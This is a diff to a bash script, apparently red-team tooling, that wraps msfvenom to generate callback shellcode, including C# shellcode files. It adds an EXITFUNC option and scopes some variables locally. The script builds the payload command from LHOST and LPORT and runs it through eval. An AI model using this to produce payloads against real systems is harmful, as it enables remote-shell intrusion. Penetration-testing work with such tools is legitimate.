@@ -68,17 +68,24 @@ prepare_msfvenom() {
         payload_format=c
         echo "Payload format not specified. Using default: $payload_format"
     fi
+    if [[ $payload_format != "exe" ]]; then
+        payload_exitfunc="thread"  # Default exit function for non-exe payloads
+    fi
 }
 
 generate_msfvenom_payload() {
     prepare_msfvenom
-    local command="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output"
+    local exitfunc_option=""
+    if [[ ! -z $payload_exitfunc ]]; then
+        exitfunc_option="EXITFUNC=$payload_exitfunc"
+    fi
+    local command="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output $exitfunc_option"
     echo "Executing command: $command" >> $trail_log
     eval $command >> $trail_log
 }
 
 create_msfvenom_csharp() {
-    payload_format="csharp"
-    payload_output="shellcode.cs"
+    local payload_format="csharp"
+    local payload_output="shellcode.cs"
     generate_msfvenom_payload
 }
